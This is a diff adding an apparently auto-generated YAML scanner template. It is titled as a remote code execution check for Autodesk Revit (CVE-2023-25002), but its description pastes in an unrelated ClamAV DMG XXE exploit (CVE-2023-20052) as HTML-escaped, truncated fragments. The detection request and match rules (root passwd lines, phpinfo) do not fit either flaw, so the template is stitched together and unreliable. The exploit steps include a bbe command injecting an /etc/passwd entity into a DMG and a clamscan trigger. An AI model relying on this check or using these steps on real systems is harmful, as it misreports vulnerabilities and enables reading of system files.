@@ -1,0 +1,125 @@
+Id:
+VulnIde: 'vuln-Tss-5653'
+Name: 'Autodesk verd 和Revit 软件远程代码执行漏洞(CVE-2023-25002)'
+CVEId: 'CVE-2023-25002'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/DTDs/PropertyList-1.0.dtd'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Autodesk verd 和Revit 软件远程代码执行漏洞(CVE-2023-25002)
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2023-20052%3Cbr%3E
+  UTE-2023-20052，ClamAV的DMG文件解析器中的信息泄露漏洞%3C/p%3E
+  %3Cp%3E使用%3Cbr%3E
+  创建恶意DMG文件%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Egit clone https://github.com/nokn0wthing/CVE-2023-20052.git
+  cd CVE-2023-20052
+  sudo docker build -t cve-2023-20052 .
+  sudo docker run -v $(pwd):/exploit -it cve-2023-20052 bash
+  genisoimage -D -V "exploit" -no-pad -r -apple -file-mode 0777 -o test.img . && dmg dmg test.img test.dmg
+  bbe -e 's|<!DOCTYPE plist PUBLIC "-//Apple Computer//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">|<!DOCTYPE plist [<!ENTITY xxe SYSTEM "/etc/passwd"> ]>|' -e 's/blkx/&xxe\;/' test.dmg -o exploit.dmg
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240627/1719419329111601.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E触发漏洞利用%3Cbr%3E
+  ' clamscan --debug exploit. dmg '%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240627/1719419330855430.png" alt="image"%3E%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # CVE-2023-20052
+  CVE-2023-20052, information leak vulnerability in the DMG file parser of ClamAV
+  Usage  
+  To create malicious DMG file
+  ```
+  git clone https://github.com/nokn0wthing/CVE-2023-20052.git
+  cd CVE-2023-20052
+  sudo docker build -t
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-9855）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109855
+  https://github.com/nokn0wthing/CVE-2023-25002
+  https://github.com/nokn0wthing/CVE-2023-20052.git
+  https://raw.githubusercontent.com/nokn0wthing/CVE-2023-25002/main/1.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Autodesk verd 和Revit 软件远程代码执行漏洞(CVE-2023-25002)
+    Description: |
+      【语料描述】Autodesk verd 和Revit 软件远程代码执行漏洞(CVE-2023-25002)
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2023-20052%3Cbr%3E
+      UTE-2023-20052，ClamAV的DMG文件解析器中的信息泄露漏洞%3C/p%3E
+      %3Cp%3E使用%3Cbr%3E
+      创建恶意DMG文件%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Egit clone https://github.com/nokn0wthing/CVE-2023-20052.git
+      cd CVE-2023-20052
+      sudo docker build -t cve-2023-20052 .
+      sudo docker run -v $(pwd):/exploit -it cve-2023-20052 bash
+      genisoimage -D -V "exploit" -no-pad -r -apple -file-mode 0777 -o test.img . && dmg dmg test.img test.dmg
+      bbe -e 's|<!DOCTYPE plist PUBLIC "-//Apple Computer//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">|<!DOCTYPE plist [<!ENTITY xxe SYSTEM "/etc/passwd"> ]>|' -e 's/blkx/&xxe\;/' test.dmg -o exploit.dmg
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240627/1719419329111601.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E触发漏洞利用%3Cbr%3E
+      ' clamscan --debug exploit. dmg '%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240627/1719419330855430.png" alt="image"%3E%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # CVE-2023-20052
+      CVE-2023-20052, information leak vulnerability in the DMG file parser of ClamAV
+      Usage  
+      To create malicious DMG file
+      ```
+      git clone https://github.com/nokn0wthing/CVE-2023-20052.git
+      cd CVE-2023-20052
+      sudo docker build -t
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-9855）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-9855)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-9855). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
